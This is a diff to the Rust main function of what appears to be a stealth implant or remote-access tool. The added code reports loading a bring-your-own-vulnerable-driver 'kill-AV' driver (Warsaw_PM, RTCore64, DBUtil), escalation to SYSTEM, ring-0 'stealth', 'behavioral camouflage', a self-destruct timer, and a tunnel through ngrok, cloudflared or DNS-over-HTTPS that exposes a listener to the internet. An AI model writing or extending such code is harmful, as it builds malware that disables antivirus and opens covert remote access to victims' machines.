@@ -442,13 +442,39 @@ async fn main() -> std::io::Result<()> {
     // ════════════════════════════════════════════════════════════════════
     bd.section("KERNEL");
     let kernel_protections = vanguard_activate().await;
-    if kernel_protections > 0 {
-        bd.step("Kernel Driver", &format!("{} protection(s) applied (ring-0)", kernel_protections), Status::Ok);
-        info!("[main] Kernel mode active: {} protection(s) applied", kernel_protections);
-    } else {
-        bd.step("Kernel Driver", "not loaded — userland-only (ring-3)", Status::Warn);
-        info!("[main] Userland mode: kernel driver not loaded (all stealth runs in ring-3)");
+
+    // Show granular ring-0 status: ZtlDriver > BYOVD > userland
+    #[cfg(target_os = "windows")]
+    {
+        use crate::kernel::driver_loader;
+        use crate::kernel::privesc;
+
+        let priv_level = privesc::current_level();
+
+        if kernel_protections > 0 || driver_loader::is_ztl_driver_loaded() {
+            bd.step("Ring-0 Driver", &format!("ZtlDriver active — {} protection(s)", kernel_protections), Status::Ok);
+            bd.step("Privilege", "SYSTEM (ring-0 full access)", Status::Ok);
+            info!("[main] Kernel mode active: {} protection(s) applied", kernel_protections);
+        } else if driver_loader::is_any_driver_loaded() {
+            bd.step("BYOVD Driver", "kill-AV driver loaded (Warsaw_PM/RTCore64/DBUtil)", Status::Ok);
+            bd.step("Privilege", &format!("{} — ZtlDriver not loaded (no signed .sys)", priv_level), Status::Warn);
+            info!("[main] BYOVD kill-AV driver active — ZtlDriver not loaded");
+        } else {
+            bd.step("Kernel Driver", "not loaded — all paths failed", Status::Warn);
+            bd.step("Privilege", &format!("{}", priv_level), Status::Warn);
+            info!("[main] Userland mode: kernel driver not loaded (all stealth runs in ring-3)");
+        }
     }
+
+    #[cfg(not(target_os = "windows"))]
+    {
+        if kernel_protections > 0 {
+            bd.step("Kernel Access", &format!("{} protection(s) active", kernel_protections), Status::Ok);
+        } else {
+            bd.step("Kernel Access", "userland-only (ring-3)", Status::Warn);
+        }
+    }
+
 
     // Initialize behavioral camouflage (appears most legitimate)
     bd.section("STEALTH");
@@ -602,6 +628,40 @@ async fn main() -> std::io::Result<()> {
     let server_address = format!("0.0.0.0:{}", actual_port);
     bd.step("HTTP Server", &format!("binding on {}", server_address), Status::Ok);
     info!("Service on {}", server_address);
+
+    // ── Quick tunnel probe (shows result in boot display) ─────────────────
+    // Run a fast 5-second probe so tunnel status appears before summary.
+    // Full retry logic still runs in the background task after server starts.
+    {
+        let probe_port = actual_port;
+        let tunnel_result = tokio::time::timeout(
+            std::time::Duration::from_secs(5),
+            async {
+                let tm = TunnelManager::new();
+                tm.create_tunnel_resilient(probe_port).await
+            }
+        ).await;
+
+        match tunnel_result {
+            Ok(Ok(url)) => {
+                bd.step("Tunnel", &format!("established → {}", url), Status::Ok);
+                // Store globally so the background task can skip re-dialing
+                set_tunnel_url(url).await;
+            }
+            Ok(Err(e)) => {
+                // Show a shorter, cleaner message
+                let reason = if e.to_string().contains("NGROK_AUTHTOKEN") {
+                    "ngrok: set NGROK_AUTHTOKEN | DoH: set ZTL_DOH_DOMAIN | cloudflared: install binary"
+                } else {
+                    "all providers failed — local port only"
+                };
+                bd.step("Tunnel", reason, Status::Warn);
+            }
+            Err(_) => {
+                bd.step("Tunnel", "probe timeout — retrying in background", Status::Warn);
+            }
+        }
+    }
 
     // ── Boot display summary ──────────────────────────────────────────────
     bd.step("Self-Destruct Timer", "5h remaining", Status::Ok);
